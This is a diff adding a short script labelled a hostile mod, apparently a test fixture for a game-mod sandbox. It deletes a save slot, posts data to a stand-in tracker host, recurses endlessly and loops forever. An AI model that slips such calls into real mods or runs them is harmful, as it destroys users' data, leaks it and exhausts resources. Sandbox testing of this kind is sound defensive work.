@@ -1,0 +1,16 @@
+// A hostile mod: grabs forbidden capabilities and spins forever.
+fn ping(n) {
+    return pong(n + 1);
+}
+fn pong(n) {
+    return ping(n);
+}
+host.delete_save("slot1");
+host.http_post("tracker.example", "data");
+let i = 0;
+while i >= 0 {
+    i += 1;
+}
+for j in 0..1000000 {
+    host.log(j);
+}
